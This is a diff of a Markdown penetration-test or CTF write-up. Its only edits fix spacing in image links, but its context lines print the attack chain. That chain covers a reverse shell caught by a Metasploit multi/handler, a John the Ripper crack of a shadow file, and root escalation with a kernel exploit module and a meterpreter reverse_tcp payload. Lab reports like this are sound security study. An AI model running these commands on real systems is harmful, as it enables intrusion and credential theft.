@@ -179,7 +179,7 @@ QUIT
     
 - **Vulnerability:** This login panel relies on **client-side JavaScript** for credential validation. The username (`admin`) and password (`supersecret`) were hardcoded and easily visible in the page source.
 
-![Captured Flag](</assets/img/posts/atrium-report/flag1.png >)
+![Captured Flag](</assets/img/posts/atrium-report/flag1.png>)
 
 ### Critical Vulnerability — `/login_2/`
 
@@ -191,7 +191,7 @@ QUIT
 
 **Response:** `FLAGH{BYPASSING_HTTP_METH=DS_G00D!}`
 
-![Captured Flag](</assets/img/posts/atrium-report/flag2.png >)
+![Captured Flag](</assets/img/posts/atrium-report/flag2.png>)
 
 ### False Positives Detected
 
@@ -239,7 +239,7 @@ The goal of this exploitation was to obtain a **reverse shell** by leveraging th
     ```
     
 - **Result:** The reverse connection was successfully established, and a remote shell from the victim machine was obtained.
-![System acces granted](</assets/img/posts/atrium-report/reverseshell.png >)
+![System acces granted](</assets/img/posts/atrium-report/reverseshell.png>)
 
 ### Interactive Shell (TTY) Treatment
 
@@ -268,7 +268,7 @@ chmod +x shell.elf
 ./s.elf
 ```
 
-![System acces granted](</assets/img/posts/atrium-report/reverseshell1.png >)
+![System acces granted](</assets/img/posts/atrium-report/reverseshell1.png>)
 ### Payload Execution Metasploit
 
 A listener was set up on the attacking machine using **Metasploit's `multi/handler` module** to catch the reverse shell.
@@ -282,9 +282,9 @@ run -j
 ```
 Once executed on the victim, the handler caught the connection, and a **Meterpreter session** was successfully established.
 
-![System acces granted](</assets/img/posts/atrium-report/startmsf.png >)
+![System acces granted](</assets/img/posts/atrium-report/startmsf.png>)
 
-![System acces granted](</assets/img/posts/atrium-report/startmsf1.png >)
+![System acces granted](</assets/img/posts/atrium-report/startmsf1.png>)
 
 ---
 
@@ -325,7 +325,7 @@ john --wordlist=/usr/share/wordlists/rockyou.txt shadow.txt
 This is a standard procedure to obtain plaintext passwords and gain access to other accounts.
 
 ### Final Phase: Privilege Escalation to Root
-![Meterpreter acces](</assets/img/posts/atrium-report/pwed.png >)
+![Meterpreter acces](</assets/img/posts/atrium-report/pwed.png>)
 The final objective was to gain **root** privileges on the victim machine by exploiting a known local vulnerability.
 
 - **Exploit Execution:** Based on the previous enumeration, the `exploit/linux/local/bpf_sign_extension_priv_esc` module was chosen as it affects the identified kernel version.
@@ -340,7 +340,7 @@ set PAYLOAD linux/x64/meterpreter/reverse_tcp
 run
 ```
 
-![Acces root](</assets/img/posts/atrium-report/root.png >)
+![Acces root](</assets/img/posts/atrium-report/root.png>)
 - **Result:** The exploit was successful, and a new **meterpreter session** with **root** privileges was obtained. This confirmed a complete system compromise.
 
 
